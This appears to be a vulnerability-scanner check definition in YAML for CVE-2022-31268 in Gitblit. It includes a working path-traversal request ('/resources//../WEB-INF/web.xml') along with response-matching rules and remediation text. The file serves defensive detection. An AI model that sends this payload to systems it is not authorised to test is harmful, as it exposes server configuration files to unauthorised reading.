@@ -1,0 +1,55 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-gitblit-resources-webxml-read
+CVEId: "CVE-2022-31268"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/resources//../WEB-INF/web.xml"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "静态资源映射未禁止 //../ 穿越 WEB-INF"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      </web-app>
+      java.sun.com
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 84
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [java]
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Gitblit resources 路径穿越读取 web.xml"
+    Description: |
+      Gitblit 1.9.x 的 /resources 静态映射未禁止双斜杠加 ../ 的穿越形式（CVE-2022-31268），可读取 WEB-INF 下部署描述符等文件。
+      判定依据：响应回显 web.xml 固有的 </web-app> 结束标签或 java.sun.com 命名空间；静态目录正常只返回 css/js，出现部署描述符即证明穿越，误报率低。
+    Solution: |
+      升级 Gitblit 至 1.9.3 以上；静态资源服务禁止穿越路径。
+  en:
+    Name: "Gitblit resources Path Traversal web.xml Read"
+    Description: |
+      The /resources static mapping of Gitblit 1.9.x allows //../ traversal (CVE-2022-31268), exposing deployment descriptors under WEB-INF.
+      Detection: the response echoes the intrinsic </web-app> closing tag or java.sun.com namespace; static dirs serve css/js only.
+    Solution: |
+      Upgrade Gitblit to 1.9.3+; reject traversal in the static handler.
